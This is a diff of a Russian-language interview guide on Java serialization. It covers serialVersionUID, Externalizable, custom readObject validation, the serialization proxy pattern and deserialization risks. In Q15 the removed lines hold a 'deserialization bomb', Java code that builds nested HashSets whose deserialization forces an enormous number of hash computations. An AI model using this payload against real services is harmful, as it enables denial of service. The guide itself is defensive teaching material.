@@ -20,6 +20,8 @@ updated: "2026-05-14"
 
 Полное руководство по вопросам собеседования на тему сериализации в `Java`. Охватывает стандартный механизм (`Serializable`, `Externalizable`), управление совместимостью (`serialVersionUID`), кастомную сериализацию, паттерн `Serialization Proxy`, безопасность десериализации, `ObjectInputFilter`, JSON-сериализацию (`Jackson`, `Gson`), сериализацию `record` и `sealed` классов, а также альтернативные форматы (`Protobuf`, `Avro`, `Kryo`).
 
+Примеры стандартной сериализации ориентированы на JDK 21. Для библиотек и Spring версия указана в соответствующем вопросе.
+
 ## Полезные ссылки
 
 ### Официальная документация
@@ -30,10 +32,11 @@ updated: "2026-05-14"
 - [Jackson Documentation](https://github.com/FasterXML/jackson-docs) — документация Jackson
 - [Protocol Buffers Language Guide](https://protobuf.dev/programming-guides/proto3/) — руководство по Protobuf
 
+- [Oracle, фильтрация при десериализации](https://docs.oracle.com/en/java/javase/21/core/serialization-filtering1.html)
+
 ### Baeldung
 
 - [Introduction to Java Serialization — Baeldung](https://www.baeldung.com/java-serialization) — основы сериализации: ObjectOutputStream, ObjectInputStream
-- [Deserialization Vulnerabilities in Java — Baeldung](https://www.baeldung.com/java-deserialization-vulnerabilities) — уязвимости десериализации и защита
 - [Intro to the Jackson ObjectMapper — Baeldung](https://www.baeldung.com/jackson-object-mapper-tutorial) — сериализация/десериализация JSON через Jackson
 - [Different Serialization Approaches for Java — Baeldung](https://www.baeldung.com/java-serialization-approaches) — сравнение подходов: Java, JSON, Protobuf, Kryo
 
@@ -108,7 +111,18 @@ updated: "2026-05-14"
 
 ## Q1. (!) Что такое сериализация и зачем она нужна?
 
-**Сериализация** — это преобразование объекта в поток байтов (или в другой формат), чтобы его можно было сохранить на диск, передать по сети или положить в кэш. Обратный процесс восстановления объекта из потока называется **десериализацией**. В `Java` стандартный механизм — классы `ObjectOutputStream` и `ObjectInputStream`, работающие с бинарным форматом, специфичным для `JVM`.
+```text
+Сервис записал локальный снимок настроек и завершился. После перезапуска доступен только файл.
+Что именно можно перенести между двумя запусками и что потребуется для восстановления?
+```
+
+```mermaid
+flowchart LR
+    A["Первый запуск"] --> S["Локальный файл"]
+    S --> B["Новый запуск"]
+```
+
+**Сериализация** – это преобразование объекта в поток байтов (или в другой формат), чтобы его можно было сохранить на диск, передать по сети или положить в кэш. Обратный процесс восстановления объекта из потока называется **десериализацией**. В `Java` стандартный механизм – классы `ObjectOutputStream` и `ObjectInputStream`, работающие с бинарным форматом, описанным в Java Object Serialization Specification.
 
 ```mermaid
 graph LR
@@ -131,19 +145,27 @@ graph LR
 
 ## Q2. (!) Что такое маркерный интерфейс `Serializable`?
 
+```text
+JDK 21, стандартный ObjectOutputStream. Корневой Order реализует Serializable.
+У Order есть обычное поле Object metadata. Сравните запуск с metadata = "draft"
+и запуск с metadata = new Object(). Оба запуска используют новый поток.
+```
+
 `Serializable` — маркерный интерфейс из `java.io` без единого метода: он только помечает класс как разрешённый к сериализации. Без него `ObjectOutputStream.writeObject()` бросит `NotSerializableException`. То есть интерфейс работает как «флаг разрешения», а не как контракт с методами.
 
 **Что следует из этого правила:**
 - Все подклассы сериализуемого класса автоматически тоже сериализуемы — флаг наследуется.
-- Все поля ссылочных типов должны быть сериализуемы — иначе при записи всего графа объект упрётся в несериализуемое поле и упадёт.
-- Несериализуемое поле либо помечают `transient` (его пропустят), либо восстанавливают вручную в `readObject` / `readResolve`.
+- При обходе графа важны фактические значения сохраняемых ссылок. Поле `Object` может содержать строку или `null`. Если его значение `new Object()`, запись по стандартной форме завершится `NotSerializableException`.
+- Несериализуемое поле либо помечают `transient` (его пропустят), затем при необходимости восстанавливают вручную в `readObject` / `readResolve`.
 
 ```java
+import java.io.Serializable;
+
 public class User implements Serializable {
     private static final long serialVersionUID = 1L;
     private final String name;
     private final int age;
-    private transient Logger log = LoggerFactory.getLogger(User.class); // не сериализуется
+    private transient int cacheHits;
 
     public User(String name, int age) {
         this.name = name;
@@ -157,9 +179,15 @@ public class User implements Serializable {
 
 ## Q3. (!) Что такое `serialVersionUID` и когда его задавать?
 
-`serialVersionUID` — это `long`-идентификатор версии сериализуемого класса, который записывается в поток. При десериализации JVM сверяет UID из потока с UID класса в текущей `JVM`; если они не совпадают — бросается `InvalidClassException`. По сути это «контрольная сумма версии класса».
+```text
+JDK 21. Два запуска обычного Serializable-класса с одинаковым полным именем.
+У писателя serialVersionUID = 1L, у читателя = 2L. Поля совпадают.
+Что произойдёт при чтении и как управлять совместимостью между выпусками?
+```
 
-**В чём подвох автоматического UID.** Если не задать `serialVersionUID` явно, `JVM` вычислит его сама — по хэшу сигнатур полей, методов, суперклассов и интерфейсов. Тогда изменения элементов, участвующих в вычислении UID, могут менять его; приватные методы в вычислении не участвуют, и ранее сохранённые данные внезапно перестают читаться. Явный UID отвязывает совместимость от случайных правок и оставляет её под вашим контролем.
+`serialVersionUID` – это `long`-идентификатор версии сериализуемого класса, который записывается в поток. При десериализации JVM сверяет UID из потока с UID класса в текущей `JVM`; если они не совпадают – бросается `InvalidClassException`. UID служит идентификатором совместимости обычного класса. У `enum` и `record` отдельные правила (Q12 и Q40).
+
+**В чём подвох автоматического UID.** Если не задать `serialVersionUID` явно, `JVM` вычислит его сама – по алгоритму, учитывающему имя класса, модификаторы, интерфейсы и выбранные объявления полей, конструкторов и методов. Тогда изменения элементов, участвующих в вычислении UID, могут менять его; приватные методы в вычислении не участвуют, и ранее сохранённые данные внезапно перестают читаться. Явный UID отвязывает совместимость от случайных правок и оставляет её под вашим контролем.
 
 ```java
 // Рекомендация: всегда задавать явно
@@ -173,14 +201,20 @@ private static final long serialVersionUID = 1L;
 | Добавление поля с default-значением | Оставить тем же |
 | Добавление `transient` поля | Оставить тем же |
 | Удаление поля | Осторожно — можно оставить, но данные потеряются |
-| Смена типа поля | Проверить совместимость и предусмотреть миграцию данных |
+| Смена типа примитивного поля | Нужна миграция, если требуется прочитать старый поток |
 | Переименование поля | Старое значение не сопоставится с новым именем без явной миграции |
 
-Joshua Bloch в *Effective Java* рекомендует **всегда** явно задавать `serialVersionUID` в каждом `Serializable`-классе.
+Для обычных сериализуемых классов с долговечным форматом задавайте UID явно. Если первая версия уже записывала данные без явного UID, перед введением поля получите значение UID из старого класса через `ObjectStreamClass.lookup(OldClass.class).getSerialVersionUID()`. Затем отдельно проверьте совместимость формы.
 
 ## Q4. Какие поля не сериализуются (`transient`, `static`)?
 
-Из потока выпадают два вида полей — и по разным причинам:
+```text
+JDK 21. У Serializable-объекта поля int value = 7 и transient int cache = 9.
+При записи static int count = 4, перед чтением его меняют на 12.
+В каждом случае используется стандартная форма, собственных хуков нет.
+```
+
+При сериализации обычного класса по умолчанию из формы исключаются два вида полей.
 - **`transient`** — явно исключаются из сериализации. После десериализации получают значение по умолчанию: `null` для ссылок, `0` для чисел, `false` для `boolean`.
 - **`static`** — не сериализуются потому, что принадлежат классу, а не экземпляру; в поток пишется состояние конкретного объекта, а не класса.
 
@@ -207,15 +241,30 @@ public class CachedResult implements Serializable {
 }
 ```
 
+В сценарии сохраняется `value = 7`. Без собственного хука `cache` становится `0`, а `count` остаётся `12`, поскольку принадлежит загруженному классу. Явная запись в пользовательском хуке меняет состав потока. `transient` в Java Serialization сам по себе не задаёт универсальное правило для JSON-библиотек.
+
 ## Q5. Что происходит с совместимостью при изменении класса между версиями?
+
+```text
+JDK 21. Сохранён объект v1: int count = 7. У того же класса v2 в двух
+независимых экспериментах либо добавили int retries = 3, либо заменили
+int count на long count. Во всех версиях задан serialVersionUID = 1L.
+Что произойдёт при чтении v1 каждой версией v2?
+```
+
+```mermaid
+flowchart LR
+    V["Поток v1 · int count"] --> A["Читатель v2 · добавлен int retries"]
+    V --> B["Читатель v2 · long count"]
+```
 
 Совпадение `serialVersionUID` само по себе не гарантирует чтение: важна совместимость сериализуемой формы и логики класса. Для несовместимых изменений нужна миграция данных или новый формат; смена UID лишь отклонит старый поток.
 
 **Совместимые изменения** (старые данные читаются при том же UID):
 - Добавление нового поля — при чтении старых данных оно получит значение по умолчанию
-- Добавление методов `writeObject`/`readObject`
+- Добавление `writeObject`/`readObject` при сохранении прежней обязательной формы и согласованной обработке дополнительных данных
 - Изменение модификатора доступа поля
-- Добавление/удаление модификатора `transient`
+- Снятие `transient` с обычного поля эквивалентно добавлению поля. Установка `transient` эквивалентна его удалению из формы.
 
 **Изменения, требующие отдельной проверки или миграции:**
 - Удаление поля (старое значение больше не попадает в объект, хотя чтение может пройти)
@@ -226,7 +275,7 @@ public class CachedResult implements Serializable {
 ```mermaid
 graph TD
     A[Класс v1<br/>serialVersionUID = 1L] -->|Добавление поля| B[Класс v2<br/>serialVersionUID = 1L<br/>✅ совместимо]
-    A -->|Смена типа поля| C[Класс v2<br/>serialVersionUID = 2L<br/>❌ несовместимо]
+    A -->|Смена типа поля| C[Класс v2<br/>serialVersionUID = 1L<br/>long count]
     B -->|Десериализация v1 данных| D[Новое поле = default]
     C -->|Десериализация v1 данных| E[InvalidClassException]
     style B fill:#c8e6c9
@@ -235,16 +284,23 @@ graph TD
 
 Для долгоживущих форматов рекомендуется переходить на форматы с явным версионированием схем (`Protobuf`, `Avro`), где эволюция модели управляется через схемы, а не через поведение `JVM`.
 
+В первом варианте `retries` получает `0`, поскольку обычный инициализатор сериализуемого класса при чтении не выполняется. Во втором чтение отклоняется из-за несовместимого примитивного поля даже при том же UID. Повышение UID помогает намеренно отклонять старые данные, для их чтения нужен совместимый формат или миграция. [Правила эволюции Java SE 21](https://docs.oracle.com/en/java/javase/21/docs/specs/serialization/version.html#type-changes-affecting-serialization)
+
 ## Q6. (!) Что такое `Externalizable` и чем отличается от `Serializable`?
 
-`Externalizable` — это `Serializable` с полным ручным контролем: вы расширяете его и реализуете `writeExternal(ObjectOutput out)` / `readExternal(ObjectInput in)`, где сами решаете, какие поля и в каком порядке писать и читать. JVM перестаёт делать что-либо за вас через рефлексию — формат целиком на вас. В обмен получаете меньший и более быстрый поток, но платите тем, что совместимость между версиями приходится поддерживать руками.
+```text
+JDK 21. Конкретный Externalizable-класс записывает имя через writeUTF
+и ID через writeInt. У класса есть только конструктор Entry(String, int).
+Что нужно для чтения и от чего зависит совместимость формата?
+```
+
+`Externalizable` – это `Serializable` с полным ручным контролем: вы расширяете его и реализуете `writeExternal(ObjectOutput out)` / `readExternal(ObjectInput in)`, где сами решаете, какие поля и в каком порядке писать и читать. Класс контролирует содержимое своего блока данных. Поток сохраняет служебную информацию, включая дескриптор класса. Порядок, типы и совместимость данных поддерживает автор класса. Выигрыш размера и скорости проверяют на своей нагрузке.
 
 | Характеристика | `Serializable` | `Externalizable` |
 |----------------|----------------|-------------------|
 | Контроль | Автоматический (рефлексия) | Полный (ручной) |
-| No-arg конструктор | Не требуется | **Обязателен** (public) |
-| Производительность | Медленнее (рефлексия) | Быстрее |
-| Размер потока | Больше (метаданные) | Меньше (только данные) |
+| No-arg конструктор | Нужен доступный у первого несериализуемого предка обычного класса | **Обязателен** (public) у конкретного класса |
+| Производительность и размер | Зависят от структуры графа | Зависят от собственного формата и реализации |
 | `transient` | Учитывается | Игнорируется (управление вручную) |
 | Сложность | Низкая | Высокая |
 
@@ -271,7 +327,20 @@ public class CompactDto implements Externalizable {
 
 Из-за ручного поддержания совместимости `Externalizable` используют реже. В современных проектах для оптимизации размера и скорости обычно выбирают `Protobuf` или `Kryo`, а не `Externalizable`.
 
+Запись сценария возможна, но при чтении без публичного конструктора без аргументов возникнет `InvalidClassException`. В примере `readExternal` читает поля в том же порядке и теми же типами, что `writeExternal`. [Java SE 21, Externalizable](https://docs.oracle.com/en/java/javase/21/docs/api/java.base/java/io/Externalizable.html)
+
 ## Q7. Как сериализуется наследование (родитель не `Serializable`)?
+
+```text
+JDK 21. User extends Base implements Serializable. Base не Serializable.
+Base() инициализирует baseCode значением 1. Перед записью baseCode = 9,
+userCode = 7. Хуков нет. Какие значения увидит читатель?
+```
+
+```mermaid
+flowchart TB
+    A["Base · baseCode"] -->|суперкласс| B["User · userCode"]
+```
 
 Если родитель **не** `Serializable`, его поля в поток не попадают — сохраняются только поля потомка. А при десериализации состояние родителя восстанавливается не из потока, а через его **no-arg конструктор**, который JVM обязана вызвать. Отсюда жёсткое требование: у несериализуемого родителя должен быть доступный конструктор без аргументов, иначе будет `InvalidClassException`.
 
@@ -283,7 +352,7 @@ graph TB
     style C fill:#c8e6c9
 ```
 
-**Если же родитель сам `Serializable`**, его поля сериализуются вместе с потомком, и при десериализации восстанавливаются прямо из потока — обычные конструкторы при этом не вызываются вовсе. Именно поэтому правило про no-arg конструктор касается только несериализуемых родителей.
+В цепочке обычных `Serializable`-классов стандартная форма охватывает сохраняемые поля каждого сериализуемого уровня. Конструкторы этих уровней пропускаются. Вызывается доступный конструктор без аргументов первого несериализуемого предка, который выполняет обычную цепочку вызовов своих предков. В сценарии получится `baseCode = 1` и `userCode = 7`.
 
 ```java
 class Animal {
@@ -301,19 +370,27 @@ class Dog extends Animal implements Serializable {
 
 ## Q8. Как сериализовать объект в файл и обратно?
 
-Запись — через связку `FileOutputStream` + `ObjectOutputStream`, чтение — `FileInputStream` + `ObjectInputStream`. `ObjectOutputStream` оборачивает файловый поток и умеет писать целые графы объектов; `try-with-resources` гарантирует, что потоки закроются и буфер сбросится на диск.
+```text
+JDK 21. Программа сохраняет два DTO в один локальный файл и читает их
+после перезапуска. Файл принадлежит приложению, классы доступны.
+Как организовать запись, чтение и обработку ошибок?
+```
+
+Запись – через связку `FileOutputStream` + `ObjectOutputStream`, чтение – `FileInputStream` + `ObjectInputStream`. `ObjectOutputStream` оборачивает файловый поток и умеет писать целые графы объектов; `try-with-resources` закрывает потоки. Для гарантии пережить сбой питания нужны отдельные меры долговечной записи.
 
 ```java
 // Запись
 try (var fos = new FileOutputStream("data.ser");
      var oos = new ObjectOutputStream(fos)) {
-    oos.writeObject(user);
+    oos.writeObject(firstUser);
+    oos.writeObject(secondUser);
 }
 
-// Чтение
+// Чтение файла, созданного и контролируемого этим приложением
 try (var fis = new FileInputStream("data.ser");
      var ois = new ObjectInputStream(fis)) {
-    User user = (User) ois.readObject();
+    User first = (User) ois.readObject();
+    User second = (User) ois.readObject();
 }
 ```
 
@@ -323,12 +400,30 @@ try (var fis = new FileInputStream("data.ser");
 - При записи нескольких объектов читать их строго в том же порядке — поток последовательный
 - Большие графы объектов могут потребовать заметный объём памяти — весь граф материализуется целиком
 
+Приведение результата определяет тип для вызывающего кода после чтения. Границу доверия проверяют до открытия объектного потока. Для архивов с известным типом см. ограничение графа в Q17.
+
 ## Q9. (!) Что такое `writeReplace` и `readResolve`?
+
+```text
+JDK 21. Первый тип должен записывать компактное представление вместо себя.
+Для второго типа вызывающий код должен получить существующий экземпляр
+после чтения. На каких этапах потока выполняются эти подстановки?
+```
+
+```mermaid
+sequenceDiagram
+    participant App
+    participant Output as ObjectOutputStream
+    participant Input as ObjectInputStream
+    App->>Output: записать объект
+    Output-->>Input: поток
+    Input-->>App: результат чтения
+```
 
 Это парные хук-методы, которые позволяют подменить объект на границах сериализации — один на входе в поток, другой на выходе.
 
 - **`writeReplace()`** вызывается **перед** записью: то, что он вернёт, сериализуется вместо исходного объекта. Так подменяют объект на прокси или компактный маркер.
-- **`readResolve()`** вызывается **после** восстановления: его результат заменяет только что десериализованный объект. Классический случай — **синглтоны**: десериализация всегда создаёт новый экземпляр, а `readResolve()` отбрасывает его и возвращает единственный существующий.
+- `readResolve()` вызывается **после** восстановления: его результат заменяет только что десериализованный объект. Классический случай – **синглтоны**: обычный объект сначала восстанавливается, затем `readResolve()` может вернуть экземпляр, который уже существует в текущем загрузчике классов.
 
 ```mermaid
 sequenceDiagram
@@ -362,79 +457,118 @@ public class Singleton implements Serializable {
 
 Без `readResolve` десериализация синглтона создаст **второй экземпляр**, нарушив контракт единственности. Это одна из причин, почему `enum`-синглтоны считаются более надёжным подходом (см. [паттерны проектирования](../../design-patterns/design-patterns-interview.md)).
 
+Подмена влияет на результат и последующие ссылки потока на этот объект. Ссылка, уже установленная при восстановлении цикла, может сохранить первоначальный объект. [Java SE 21, readResolve](https://docs.oracle.com/en/java/javase/21/docs/specs/serialization/input.html#the-readresolve-method)
+
 ## Q10. (!) Как использовать custom `writeObject`/`readObject`?
 
-Эти методы добавляют свою логику в стандартный механизм, не отказываясь от него полностью (как `Externalizable`): JVM сначала делает свою работу, а вы дописываете нужное вокруг. Их нельзя «объявить» — JVM ищет их рефлексией по **строго фиксированной сигнатуре**, поэтому даже опечатка в типе аргумента приведёт к тому, что метод тихо не вызовется.
+```text
+JDK 21. Формат DTO должен сохранять обычные поля и дополнительно int revision,
+который хранится в transient-поле и не входит в список сериализуемых полей.
+Как согласовать хуки, стандартные поля и дополнительные данные в потоке?
+```
+
+`writeObject` и `readObject` вызываются для обычного `Serializable`-класса, если объявлены с нужной сигнатурой. Класс управляет своим блоком данных. Для стандартной части в этом примере используются `defaultWriteObject` и `defaultReadObject`. Собственные значения читаются теми же операциями и в том же порядке, что при записи.
 
 ```java
-public class SecureData implements Serializable {
-    private static final long serialVersionUID = 1L;
-    private String publicData;
-    private transient String sensitiveData;
+import java.io.*;
 
-    // Сигнатура ОБЯЗАТЕЛЬНА: private void writeObject(ObjectOutputStream)
-    private void writeObject(ObjectOutputStream oos) throws IOException {
-        oos.defaultWriteObject();              // записать все не-transient поля
-        oos.writeObject(encrypt(sensitiveData)); // дополнительная логика
+final class VersionedDto implements Serializable {
+    @Serial private static final long serialVersionUID = 1L;
+    private String name;
+    private transient int revision;
+
+    VersionedDto(String name, int revision) {
+        this.name = name;
+        this.revision = revision;
     }
 
-    // Сигнатура ОБЯЗАТЕЛЬНА: private void readObject(ObjectInputStream)
-    private void readObject(ObjectInputStream ois) throws IOException, ClassNotFoundException {
-        ois.defaultReadObject();               // прочитать все не-transient поля
-        this.sensitiveData = decrypt((String) ois.readObject());
+    @Serial
+    private void writeObject(ObjectOutputStream out) throws IOException {
+        out.defaultWriteObject();
+        out.writeInt(revision);
     }
 
-    private String encrypt(String data) { /* ... */ return data; }
-    private String decrypt(String data) { /* ... */ return data; }
+    @Serial
+    private void readObject(ObjectInputStream in)
+            throws IOException, ClassNotFoundException {
+        in.defaultReadObject();
+        int storedRevision = in.readInt();
+        if (name == null || storedRevision < 0) {
+            throw new InvalidObjectException("Invalid DTO");
+        }
+        revision = storedRevision;
+    }
 }
 ```
 
-**Ключевые правила:**
-1. Вызывать `defaultWriteObject()`/`defaultReadObject()` **первыми** — JVM запишет/прочитает не-`transient` поля стандартно, и это сохранит совместимость при добавлении новых полей
-2. Порядок записи и чтения дополнительных данных должен совпадать — поток последовательный
-3. Методы должны быть `private` — иначе JVM их не найдёт и применит дефолтную логику
-4. В `readObject` обязательно **валидировать** восстановленные данные — это фактически конструктор из недоверенных байтов (см. Q11)
+В этом формате стандартная часть идёт первой. Если вместо неё объявлен собственный контракт полей, можно использовать `putFields`/`readFields` (Q35). Ввод дополнительных данных в уже существующий формат требует отдельного правила чтения старых записей. `@Serial` доступна с Java 14 и помогает инструментам проверить объявление. [Java SE 21, хуки потока](https://docs.oracle.com/en/java/javase/21/docs/specs/serialization/output.html#the-writeobject-method)
 
 ## Q11. Как правильно валидировать данные в `readObject`?
 
-**Главная идея:** `readObject` — это скрытый «публичный конструктор», который собирает объект из произвольных байтов в обход обычных конструкторов и их проверок. Если в нём не повторить инварианты, атакующий подсунет поток, создающий объект в заведомо невозможном состоянии (например, `start > end`). Поэтому валидацию из конструктора дублируют после `defaultReadObject()`.
+```text
+JDK 21. У обычного Serializable-класса Period две изменяемые java.util.Date.
+Конструктор запрещает null и start > end. После чтения из старого локального
+архива объект должен сохранить и порядок дат, и владение своими копиями.
+```
+
+Проверки конструктора обычного `Serializable`-класса нужно выполнить и на пути чтения. Для мутабельных данных сначала сделайте копии, проверьте именно их и только затем присвойте полям. `readFields` даёт доступ к восстановленным значениям без их назначения полям класса.
 
 ```java
-public class Period implements Serializable {
-    private static final long serialVersionUID = 1L;
-    private final Date start;
-    private final Date end;
+import java.io.*;
+import java.util.Date;
 
-    public Period(Date start, Date end) {
-        if (start.compareTo(end) > 0)
-            throw new IllegalArgumentException("start > end");
-        this.start = new Date(start.getTime()); // defensive copy
-        this.end = new Date(end.getTime());
+final class Period implements Serializable {
+    @Serial private static final long serialVersionUID = 1L;
+    private Date start;
+    private Date end;
+
+    Period(Date start, Date end) {
+        if (start == null || end == null) {
+            throw new IllegalArgumentException("Missing bounds");
+        }
+        assignCopies(start, end);
     }
 
-    private void readObject(ObjectInputStream ois)
+    private void assignCopies(Date first, Date last) {
+        Date startCopy = new Date(first.getTime());
+        Date endCopy = new Date(last.getTime());
+        if (startCopy.after(endCopy)) {
+            throw new IllegalArgumentException("start > end");
+        }
+        start = startCopy;
+        end = endCopy;
+    }
+
+    @Serial
+    private void readObject(ObjectInputStream in)
             throws IOException, ClassNotFoundException {
-        ois.defaultReadObject();
-
-        // 1. Валидация инвариантов — как в конструкторе!
-        if (start.compareTo(end) > 0)
-            throw new InvalidObjectException("start > end");
-
-        // 2. Defensive copy мутабельных полей
-        // (для final полей — через Serialization Proxy)
+        ObjectInputStream.GetField fields = in.readFields();
+        if (!(fields.get("start", null) instanceof Date first)
+                || !(fields.get("end", null) instanceof Date last)) {
+            throw new InvalidObjectException("Missing or invalid bounds");
+        }
+        try {
+            assignCopies(first, last);
+        } catch (IllegalArgumentException ex) {
+            InvalidObjectException invalid = new InvalidObjectException(ex.getMessage());
+            invalid.initCause(ex);
+            throw invalid;
+        }
     }
 }
 ```
 
-Рекомендации Joshua Bloch (*Effective Java*, Item 88):
-- Валидировать **все** инварианты после `defaultReadObject()`
-- При нарушении бросать `InvalidObjectException`
-- Делать defensive copy мутабельных полей
-- Не вызывать переопределяемые методы в `readObject`
+Пример рассчитан на доверенный архив с обычными значениями `java.util.Date`. Не вызывайте переопределяемые методы самого восстанавливаемого объекта. Для `final`-полей удобно восстанавливать объект через конструктор с прокси из Q13. Проверка состояния объекта дополняет ограничения источника и фильтра из Q17–Q18. [Java SE 21, восстановление и валидация](https://docs.oracle.com/en/java/javase/21/docs/specs/serialization/input.html)
 
 ## Q12. Как сериализовать `enum` в `Java`?
 
-Никак специально — `enum` сериализуется **по имени константы**, а не по полям. В поток уходит только строка-имя, а при чтении JVM вызывает `Enum.valueOf(класс, имя)` и возвращает ту же самую константу из класса. Поэтому идентичность сохраняется автоматически: `Status.ACTIVE` после round-trip остаётся тем же объектом.
+```text
+JDK 21. В архив записали Status.ACTIVE, у которой был код 1.
+В новом запуске имя ACTIVE сохранено, а код в объявлении изменён на 2.
+Что вернёт чтение и что изменится, если переименовать константу?
+```
+
+Никак специально – `enum` сериализуется **по имени константы**, а значения полей константы берутся из класса у читателя. В поток уходит только строка-имя, а при чтении JVM вызывает `Enum.valueOf(класс, имя)` и возвращает ту же самую константу из класса. Поэтому идентичность сохраняется автоматически: `Status.ACTIVE` после round-trip остаётся тем же объектом.
 
 ```java
 public enum Status { ACTIVE, INACTIVE }
@@ -447,22 +581,42 @@ public enum Status { ACTIVE, INACTIVE }
 - Идентичность экземпляров гарантирована — в отличие от обычных классов, дубликата константы не возникнет
 - Именно из-за этой гарантии `enum` — **лучший способ реализации синглтона** в `Java` (Effective Java, Item 3): защита от дублирования встроена в язык, `readResolve` писать не нужно
 
+В сценарии вернётся `Status.ACTIVE` с кодом `2`. Если эквивалентного имени в новой версии нет, чтение завершится `InvalidObjectException`. `serialVersionUID` у `enum` фиксирован на `0L`, пользовательские хуки подмены игнорируются. [Java SE 21, enum в потоке](https://docs.oracle.com/en/java/javase/21/docs/specs/serialization/serial-arch.html#serialization-of-enum-constants)
+
 ## Q13. (!) Что такое `Serialization Proxy Pattern` и зачем он нужен?
 
-`Serialization Proxy Pattern` (Effective Java, Item 90) сериализует не сам объект, а маленький **приватный вложенный класс-прокси** с минимумом данных для восстановления. Идея: не пускать байты потока напрямую в объект, а заставить их пройти через обычный конструктор. Это одним приёмом снимает главные боли стандартной сериализации — обход проверок инвариантов, невозможность восстановить `final`-поля без рефлексии и уязвимость к подделке потока.
+```text
+JDK 21. У final Serializable-класса Period два final-поля. При чтении нужно
+вызвать его обычный конструктор и принимать только формат из двух чисел.
+Как организовать запись и восстановление?
+```
+
+```mermaid
+flowchart LR
+    A["Period · два final-поля"] --> F["Доверенный архив"]
+    F --> B["Чтение Period"]
+```
+
+`Serialization Proxy Pattern` (Effective Java, Item 90) сериализует не сам объект, а маленький **приватный вложенный класс-прокси** с минимумом данных для восстановления. Идея: не пускать байты потока напрямую в объект, а заставить их пройти через обычный конструктор. Конструктор проверяет инварианты и присваивает `final`-поля. Прокси ограничивает путь восстановления этого типа. Доверие к источнику и ограничения всего графа проверяются отдельно.
 
 **Как устроено (4 шага в коде ниже):** `writeReplace()` отдаёт в поток прокси вместо объекта → `readObject()` основного класса запрещает прямую десериализацию → прокси хранит сырые данные → `readResolve()` прокси вызывает настоящий конструктор, где срабатывают валидация и defensive copy.
 
 ```java
-public class Period implements Serializable {
+import java.io.*;
+import java.util.Date;
+
+public final class Period implements Serializable {
+    @java.io.Serial
+    private static final long serialVersionUID = 1L;
     private final Date start;
     private final Date end;
 
     public Period(Date start, Date end) {
-        if (start.compareTo(end) > 0)
-            throw new IllegalArgumentException("start > end");
         this.start = new Date(start.getTime());
         this.end = new Date(end.getTime());
+        if (this.start.after(this.end)) {
+            throw new IllegalArgumentException("start > end");
+        }
     }
 
     // 1. Подменяем объект на прокси перед сериализацией
@@ -479,17 +633,17 @@ public class Period implements Serializable {
     // 3. Приватный прокси с данными
     private static class SerializationProxy implements Serializable {
         private static final long serialVersionUID = 1L;
-        private final Date start;
-        private final Date end;
+        private final long startMillis;
+        private final long endMillis;
 
         SerializationProxy(Period p) {
-            this.start = p.start;
-            this.end = p.end;
+            startMillis = p.start.getTime();
+            endMillis = p.end.getTime();
         }
 
         // 4. Восстановление через обычный конструктор
         private Object readResolve() {
-            return new Period(start, end); // валидация и defensive copy!
+            return new Period(new Date(startMillis), new Date(endMillis));
         }
     }
 }
@@ -508,148 +662,148 @@ sequenceDiagram
     Note over Stream: десериализация
     Stream->>Proxy: восстановить прокси
     Note over Proxy: readResolve()
-    Proxy->>Obj: new Period(start, end)
+    Proxy->>Obj: new Period(даты из миллисекунд)
     Note over Obj: Валидация в конструкторе!
 ```
 
 ## Q14. Какие плюсы и минусы у `Serialization Proxy Pattern`?
 
+```text
+JDK 21. Для immutable Period рассматривают serialization proxy. У первого
+варианта модели класс final и содержит две даты. У второго экземпляр должен
+сохранить цикл, который проходит через ссылку на него самого.
+```
+
 **Плюсы:**
 - Объект восстанавливается через **обычный конструктор** — значит, проверяются все инварианты, бесплатно и без дублирования логики
 - Работает с `final`-полями — конструктор присваивает их штатно, чего не умеет кастомный `readObject`
-- Защищает от атак — прямая десериализация основного класса запрещена, мимо валидации не пройти
+- Прямое восстановление основного класса отклоняется, а путь через прокси повторно проверяет инварианты
 - Не зависит от внутренней структуры класса — поля можно менять, не ломая формат
 
 **Минусы:**
-- Несовместим с наследованием — у расширяемого класса прокси вернёт родительский тип
+- Простой прокси для базового класса восстанавливает только этот тип. Открытая иерархия требует отдельного контракта для подтипов.
 - Дополнительный объект и вызов конструктора дают накладные расходы, величина зависит от нагрузки
-- Не работает при циклических ссылках объекта на себя
+- Прямой перенос циклического графа через такую подмену ненадёжен. Ссылку на исходный объект могут восстанавливать до завершения подмены. Для циклов нужен отдельный формат, например ссылки по ID с последующей сборкой графа.
 
 **На собеседовании** упоминание этого паттерна — сильный сигнал: кандидат читал *Effective Java* и понимает компромиссы стандартной сериализации, а не просто помнит `implements Serializable`.
 
 ## Q15. (!) Какие риски безопасности у `Java Serialization`?
 
-Десериализация недоверенного потока — одна из самых опасных операций в `Java`. Корень проблемы в том, что `readObject` исполняет код (конструкторы, статические блоки, `readObject` вложенных классов) ещё до того, как приложение увидит результат и сможет его проверить. Отсюда три класса рисков:
-
-1. **Remote Code Execution (RCE)** — поток подобран так, чтобы при чтении сработала опасная цепочка вызовов в библиотеках classpath (gadget chain, см. Q16)
-2. **Denial of Service (DoS)** — специально сконструированный поток вгоняет в бесконечный цикл, `OutOfMemoryError` или 100% CPU
-3. **Нарушение инвариантов** — объект собирается в невозможном состоянии мимо конструкторов (см. Q11)
-
-**Пример DoS** (так называемая *deserialization bomb*):
-
-```java
-// Создаёт объект, десериализация которого требует вычисления 2^100 хэшей
-Set<Object> root = new HashSet<>();
-Set<Object> s1 = root, s2 = new HashSet<>();
-for (int i = 0; i < 100; i++) {
-    Set<Object> t1 = new HashSet<>(), t2 = new HashSet<>();
-    t1.add("foo"); // заставляет hashCode() вычисляться
-    s1.add(t1); s1.add(t2);
-    s2.add(t1); s2.add(t2);
-    s1 = t1; s2 = t2;
-}
+```text
+Сервис Java 21 принимает файлы от пользователей. После readObject()
+он проверяет тип результата и инварианты. Какие риски остаются до проверки
+и какие защитные меры меняют границу доверия?
 ```
 
-Подробнее о [безопасности приложений](../../security/application-security-interview.md).
+`ObjectInputStream.readObject()` начинает восстанавливать граф до того, как вызывающий код получает результат. Уже при чтении могут выполняться код классов и хуки восстановления. Проверка типа готового объекта полезна для контракта приложения, но к этому моменту она уже не может предотвратить работу, выполненную при чтении.
+
+- **Выполнение нежелательного кода.** Состав графа и классы среды влияют на то, что будет вызвано при восстановлении.
+- **Исчерпание ресурсов.** Вход может потребовать слишком много памяти или времени ещё до возвращения результата.
+- **Нарушение инвариантов.** Обычный `Serializable`-объект восстанавливается в обход собственного конструктора. При необходимости проверку выполняют в хуке чтения, как в Q11.
+
